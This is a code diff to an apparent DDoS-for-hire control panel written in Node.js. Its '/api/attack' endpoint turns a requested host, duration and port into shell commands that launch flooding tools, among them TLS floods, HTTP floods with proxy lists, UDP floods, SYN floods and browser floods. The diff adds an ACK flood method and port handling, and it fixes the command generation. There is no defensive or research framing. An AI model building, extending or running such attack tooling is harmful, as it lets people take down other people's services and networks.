@@ -23,27 +23,29 @@ const methods = {
   UDPPPS: 'new',
   FLH: 'flh',
   FLOODX: 'floodx.js',
+  ACK: 'ack',
 };
 
 // pid -> { child, method, host, startedAt }
 const activeProcesses = new Map();
 
-function generateCommand(method, host, time) {
+function generateCommand(method, host, time, port) {
   switch (method) {
     case 'TLS':       return `node tls.js ${host} ${time} 4 proxy.txt 32`;
     case 'TLSV4':     return `node tlsv4.js ${host} ${time} 50 8`;
     case 'FLOOD':     return `node flood.js ${host} ${time} 50 4 proxy.txt`;
     case 'FLOODX':    return `node floodx.js ${host} ${time} 8 3 proxy.txt`;
     case 'FLOODV2':   return `node m-flood.js ${host} ${time} 32 4 proxy.txt --full`;
-    case 'TCPSYN':     return `./coli ${host} ${port} 16 ${time}`;
+    case 'TCPSYN':    return `./coli ${host} ${port} 16 ${time}`;
     case 'TLSV2':     return `node tlsv2.js ${host} ${time} 64 4 proxy.txt`;
     case 'SPACE':     return `./flh ${host} ${time} 32 4 proxy.txt --origin-kill`;
     case 'SCRAPE':    return `node sc.js`;
-    case 'UDPGBPS':        return `./new ${host} ${time} ${time} 32 --bw`;
+    case 'UDPGBPS':   return `./new ${host} ${port} ${time} 32 --bw`;
     case 'BROWSER':   return `node browser.js ${host} ${time} 2 1 3`;
-    case 'UDPPPS':       return `./new ${host} ${port} ${time} 32 --pps`;
-    case 'FLH': return `./flh ${host} ${time} 32 4 proxy.txt --origin-kill`;
+    case 'UDPPPS':    return `./new ${host} ${port} ${time} 32 --pps`;
+    case 'FLH':       return `./flh ${host} ${time} 32 4 proxy.txt --origin-kill`;
     case 'PRIVZ':     return `./priv-z -target ${host} -time ${time} -rate 10000 -threads 512`;
+    case 'ACK':       return `./ack ${host} ${port} ${time} 6`;
     default:          return null;
   }
 }
@@ -66,7 +68,8 @@ app.get('/api/attack', auth, (req, res) => {
     return res.status(400).json({ error: 'host and time are required' });
   }
 
-  const command = generateCommand(method, host, time);
+  const port = req.query.port ? parseInt(req.query.port, 10) : 80;
+  const command = generateCommand(method, host, time, port);
   if (!command) {
     return res.status(400).json({ error: 'Command not generated' });
   }
@@ -107,9 +110,7 @@ app.get('/api/attack', auth, (req, res) => {
   return res.json({ status: 'Attack initiated', pid, host, time, method });
 });
 
-// ===== STOP (filter by method optional) =====
-// /api/stop?key=yeah              Ã¢ÂÂ stop semua
-// /api/stop?key=yeah&method=TLS   Ã¢ÂÂ stop method TLS saja
+// ===== STOP =====
 app.get('/api/stop', auth, (req, res) => {
   const { method } = req.query;
   const targetMethod = method ? method.toUpperCase() : null;
